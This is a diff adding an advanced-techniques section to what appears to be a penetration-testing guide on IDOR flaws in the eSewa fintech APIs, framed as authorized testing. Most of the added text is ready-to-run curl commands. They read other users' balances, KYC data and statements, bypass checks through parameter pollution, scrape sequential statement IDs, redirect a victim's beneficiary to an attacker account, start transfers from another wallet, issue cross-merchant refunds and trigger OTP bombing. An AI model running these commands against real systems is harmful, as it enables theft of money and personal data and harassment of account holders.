@@ -100,6 +100,147 @@ Key indicators of IDOR:
 - For confirmed IDOR: show baseline (own data), cross-access (other's data), and control (other user's legitimate access) — three requests minimum.
 - Redact actual sensitive data in findings but prove the fields differ between users.
 
+## Advanced techniques
+
+### Fintech-specific IDOR targets
+
+```bash
+# High-value fintech endpoints to systematically test
+TARGETS=(
+  "/api-gw/esewa-user/api/gprs/user/profile"
+  "/api-gw/esewa-user/api/gprs/user/balance"
+  "/api-gw/esewa-user/api/gprs/user/statement"
+  "/api-gw/esewa-user/api/gprs/user/kyc"
+  "/api-gw/esewa-user/api/gprs/user/linked-banks"
+  "/api-gw/esewa-user/api/gprs/user/beneficiaries"
+  "/api-gw/esewa-txn/api/gprs/transactions"
+  "/api-gw/esewa-txn/api/gprs/transaction/{txn_id}"
+  "/api-gw/esewa-txn/api/gprs/transaction/{txn_id}/receipt"
+  "/api-gw/esewa-notification/api/gprs/notifications"
+)
+for EP in "${TARGETS[@]}"; do
+  EP_RESOLVED="${EP//\{txn_id\}/$TARGET_TXN_ID}"
+  STATUS=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "%{http_code}" \
+    -H "Authorization: Bearer ${TOKEN_A}" \
+    "https://TARGET${EP_RESOLVED}")
+  echo "$EP → $STATUS"
+done
+```
+
+### ID parameter pollution for IDOR bypass
+
+```bash
+# When standard ID swap returns 403, try parameter pollution
+# Duplicate param — some frameworks take the last value
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/user/profile?esewa_id=${ESEWA_ID_A}&esewa_id=${ESEWA_ID_B}"
+
+# JSON body override when ID is also in URL
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d "{\"esewa_id\":\"${ESEWA_ID_B}\"}" \
+  "https://TARGET/api/user/${ESEWA_ID_A}/transactions"
+
+# Array injection — request multiple IDs at once
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d "{\"esewa_ids\":[\"${ESEWA_ID_A}\",\"${ESEWA_ID_B}\"]}" \
+  "https://TARGET/api/users/bulk-profile"
+```
+
+### IDOR in PDF/statement generation
+
+```bash
+# Statement downloads often use predictable filenames or IDs
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/statements/download?user_id=${ESEWA_ID_B}&month=2024-01"
+# Check: does it return B's statement PDF?
+
+# Try sequential statement IDs
+for ID in $(seq 1000 1010); do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "Statement $ID → %{http_code} (%{size_download} bytes)\n" \
+    -H "Authorization: Bearer ${TOKEN_A}" \
+    "https://TARGET/api/statements/$ID"
+done
+```
+
+### Write-IDOR escalation on fintech endpoints
+
+```bash
+# If read-IDOR confirmed, test write operations (highest severity)
+# Change beneficiary on another user's account
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d '{"beneficiary_name":"Attacker","account":"ATTACKER_ACCT"}' \
+  "https://TARGET/api/users/${ESEWA_ID_B}/beneficiaries"
+
+# Initiate transfer from another user's wallet
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d '{"amount":1,"recipient":"${ESEWA_ID_A}"}' \
+  "https://TARGET/api/users/${ESEWA_ID_B}/transfer"
+```
+
+### Cross-merchant IDOR in payment gateway APIs
+
+```bash
+# If the target acts as a payment gateway for merchants,
+# test cross-merchant data access
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${MERCHANT_A_TOKEN}" \
+  "https://TARGET/api/merchant/${MERCHANT_B_ID}/transactions"
+
+# Merchant settlement reports
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${MERCHANT_A_TOKEN}" \
+  "https://TARGET/api/settlements?merchant_id=${MERCHANT_B_ID}"
+
+# Refund endpoints — can merchant A refund merchant B's transactions?
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${MERCHANT_A_TOKEN}" \
+  -H "Content-Type: application/json" \
+  -d '{"transaction_id":"MERCHANT_B_TXN","reason":"test"}' \
+  "https://TARGET/api/refund"
+```
+
+### IDOR in notification and OTP endpoints
+
+```bash
+# View another user's notification history
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer ${TOKEN_A}" \
+  "https://TARGET/api/users/${ESEWA_ID_B}/notifications"
+
+# Trigger OTP to another user's phone (abuse for OTP bombing)
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST -H "Authorization: Bearer ${TOKEN_A}" \
+  -H "Content-Type: application/json" \
+  -d "{\"esewa_id\":\"${ESEWA_ID_B}\",\"action\":\"resend_otp\"}" \
+  "https://TARGET/api/otp/send"
+```
+
+### Severity assessment for fintech IDOR
+
+| Data accessed | Impact | Severity |
+|---|---|---|
+| Balance of another user | Financial data exposure | Critical |
+| Transaction history with amounts | Full financial profile leak | Critical |
+| Initiate transfer from another wallet | Direct financial loss | Critical |
+| KYC documents (ID card, photo) | Identity theft enablement | Critical |
+| Profile (name, phone, email) | PII exposure | High |
+| Statement/receipt download | Financial data + PII | High |
+| Linked bank account details | Sensitive financial metadata | High |
+| Notification history | Behavioral pattern leakage | Medium |
+| Account existence confirmation | User enumeration | Low |
+
 ## What to report
 
 - **Critical**: Can read another user's balance or initiate transactions on their behalf.
